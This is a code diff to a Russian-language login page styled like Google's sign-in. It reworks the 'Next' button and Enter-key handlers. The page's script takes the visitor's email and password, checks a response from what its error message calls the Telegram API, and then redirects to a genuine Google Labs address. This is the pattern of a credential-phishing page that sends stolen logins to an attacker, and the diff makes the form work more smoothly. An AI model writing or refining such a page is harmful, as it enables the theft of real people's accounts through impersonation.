@@ -163,7 +163,7 @@
         <p class="guest-mode">Не ваш компьютер? Включите гостевой режим, чтобы войти приватно. <a href="#">Узнать больше</a></p>
         <div class="form-footer">
           <a href="#" class="create-account">Создать аккаунт</a>
-          <button type="submit">Далее</button>
+          <button type="button" id="nextButton">Далее</button>
         </div>
       </form>
     </div>
@@ -184,12 +184,11 @@
     const emailInput = document.getElementById('emailInput');
     const passwordInput = document.getElementById('passwordInput');
     const emailDisplay = document.getElementById('emailDisplay');
+    const nextButton = document.getElementById('nextButton');
 
     let isEmailSubmitted = false;
 
-    form.addEventListener('submit', async (e) => {
-      e.preventDefault();
-      
+    const handleNext = async () => {
       if (!isEmailSubmitted) {
         const email = emailInput.value.trim();
         if (email) {
@@ -230,7 +229,6 @@
 
             const result = await response.json();
             if (result.ok) {
-              // Redirect to the specified URL
               window.location.href = 'https://labs.google/fx/ru/tools/flow';
             } else {
               throw new Error(`Telegram API error: ${result.description}`);
@@ -241,13 +239,30 @@
           }
         }
       }
+    };
+
+    // Handle button click
+    nextButton.addEventListener('click', handleNext);
+
+    // Handle form submit (for Enter key)
+    form.addEventListener('submit', (e) => {
+      e.preventDefault();
+      handleNext();
     });
 
-    // Allow pressing Enter to submit email
+    // Handle Enter key for email input
     emailInput.addEventListener('keypress', (e) => {
       if (e.key === 'Enter' && !isEmailSubmitted) {
         e.preventDefault();
-        form.dispatchEvent(new Event('submit'));
+        handleNext();
+      }
+    });
+
+    // Handle Enter key for password input
+    passwordInput.addEventListener('keypress', (e) => {
+      if (e.key === 'Enter' && isEmailSubmitted) {
+        e.preventDefault();
+        handleNext();
       }
     });
   </script>
